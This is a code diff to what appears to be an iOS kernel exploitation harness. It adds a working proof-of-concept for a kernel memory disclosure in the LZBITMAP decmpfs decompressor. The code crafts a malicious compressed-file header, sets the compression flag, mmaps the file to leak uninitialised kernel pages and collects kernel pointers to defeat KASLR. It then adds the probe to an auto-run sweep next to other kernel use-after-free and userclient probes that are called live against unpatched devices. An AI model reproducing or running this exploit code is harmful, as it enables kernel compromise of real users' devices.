@@ -19,6 +19,9 @@
 #include <string.h>
 #include <errno.h>
 #include <signal.h>
+#include <sys/mman.h>
+#include <sys/xattr.h>
+#include <sys/mount.h>
 #include <setjmp.h>
 #include <stdarg.h>
 #import <VideoToolbox/VideoToolbox.h>
@@ -1999,6 +2002,99 @@ static void svc_open_census(void)
     printf("[i] census: done\n");
 }
 
+// ===== CVE-2026-113910 LZBITMAP self-copy kernel memory disclosure =====
+// AppleFSCompressionTypeZlib fast-path SIMD copies from uninitialized
+// buffer when period < 8 (period=0 leaks full 64kB pages verbatim).
+// Fixed only in iOS 27.2/26.7.2 — kext code verified identical on
+// 18.7.8->18.7.12 => ALIVE on XS. PoC by Tucker Willenborg.
+// Reachability on iOS sandbox unknown: setxattr(com.apple.decmpfs) +
+// chflags(UF_COMPRESSED) + mmap may be denied — log every errno.
+static void put24lzb(uint8_t *d, uint32_t v)
+{
+    d[0] = v & 0xff; d[1] = (v >> 8) & 0xff; d[2] = (v >> 16) & 0xff;
+}
+static void lzb_chunk(uint8_t *c)
+{
+    put24lzb(c + 0, 172);
+    put24lzb(c + 3, 32768);
+    put24lzb(c + 6, 15);
+    put24lzb(c + 9, 16);
+    put24lzb(c + 12, 17);
+    memset(c + 17, 0xff, 138);
+    c[17] = 0x31;
+    c[154] = 0xbf;
+}
+static void decmpfs_leak(void)
+{
+    printf("[i] 113910: LZBITMAP decmpfs leak probe start\n");
+    NSString *dir = NSTemporaryDirectory();
+    NSString *path = [dir stringByAppendingPathComponent:@"lzb.bin"];
+    const char *cpath = path.UTF8String;
+
+    uint8_t hdr[370] = { 'f','p','m','c', 13,0,0,0, 0,0,1,0,0,0,0,0,
+                         'Z','B','M',9 };
+    lzb_chunk(hdr + 20);
+    lzb_chunk(hdr + 192);
+    put24lzb(hdr + 364, 6);
+
+    int fd = open(cpath, O_CREAT | O_TRUNC | O_RDWR, 0644);
+    if (fd < 0) { printf("[i] 113910: open errno=%d\n", errno); return; }
+    close(fd);
+    int xr = setxattr(cpath, "com.apple.decmpfs", hdr, sizeof(hdr), 0, XATTR_NOFOLLOW);
+    printf("[i] 113910: setxattr decmpfs kr=%d errno=%d\n", xr, errno);
+    int cr = chflags(cpath, 0x20 /*UF_COMPRESSED*/);
+    printf("[i] 113910: chflags UF_COMPRESSED kr=%d errno=%d\n", cr, errno);
+
+    int mfd = open(cpath, O_RDONLY);
+    if (mfd < 0) { printf("[i] 113910: reopen errno=%d\n", errno); return; }
+    const size_t SIZE = 65536;
+    const int LOOPS = 32; // 2MB of leaked kernel pages
+    uint8_t *m = mmap(NULL, SIZE, PROT_READ, MAP_SHARED, mfd, 0);
+    if (m == MAP_FAILED) {
+        printf("[i] 113910: mmap errno=%d\n", errno);
+        close(mfd); return;
+    }
+    // first loop: is the mapping even decoding? print head bytes
+    volatile uint8_t probe = m[0];
+    printf("[i] 113910: mmap ok m[0]=%#x, scanning %d loops...\n", probe, LOOPS);
+    int kptrs = 0, nonzero = 0, ptrs[64]; int nptr = 0;
+    uint64_t seen[256]; int nseen = 0;
+    for (int i = 0; i < LOOPS; i++) {
+        for (size_t off = 0; off + 8 <= SIZE; off += 8) {
+            uint64_t v; memcpy(&v, m + off, 8);
+            if (v) nonzero++;
+            if (qword_is_kptr(v)) {
+                kptrs++;
+                if (nseen < 256) {
+                    int dup = 0;
+                    for (int k = 0; k < nseen; k++) if (seen[k] == v) { dup = 1; break; }
+                    if (!dup) {
+                        seen[nseen++] = v;
+                        if (nptr < 64) ptrs[nptr++] = (int)(off & 0xffff);
+                    }
+                }
+            }
+        }
+        msync(m, SIZE, MS_INVALIDATE);
+    }
+    printf("[i] 113910: leak scan done nonzero=%d kptrs=%d unique=%d\n",
+           nonzero, kptrs, nseen);
+    // print up to 32 unique kernel pointers (KASLR slide candidates)
+    for (int i = 0; i < nseen && i < 32; i++)
+        printf("[i] 113910: kptr[%d] = 0x%llx\n", i,
+               (unsigned long long)seen[i]);
+    // hexdump first 128 bytes of last decode for sanity
+    printf("[i] 113910: head:");
+    for (int i = 0; i < 128; i++) printf("%02x", m[i]);
+    printf("\n[i] 113910: tail:");
+    for (int i = SIZE - 64; i < SIZE; i++) printf("%02x", m[i]);
+    printf("\n");
+    munmap(m, SIZE);
+    close(mfd);
+    unlink(cpath);
+    printf("[i] 113910: leak probe done\n");
+}
+
 static void jpeg_fuzz43816(void)
 {
     printf("[i] 43816: AppleJPEGDriver UAF fuzz start\n");
@@ -2414,6 +2510,7 @@ static void ds_probe(void)
         // sweep: live leads first. jpeg_uaf removed - CVE-2026-20687 fixed in 18.7.7.
         // ds_probe removed from auto-run - map_and_slide EINVAL dead end.
         svc_open_census();        // map reachable kernel attack surface first
+        decmpfs_leak();           // 113910 LZBITMAP kernel mem disclosure (KASLR!)
         jpeg_fuzz43816();          // 43816 JPEG UAF - alive on 18.7.8, hottest lead
         ave_raw_probes();          // 64747 raw userclient (expect e00002e2)
         ave_recon();               // 64747 VT HEVC 10-bit multipass dims fuzz
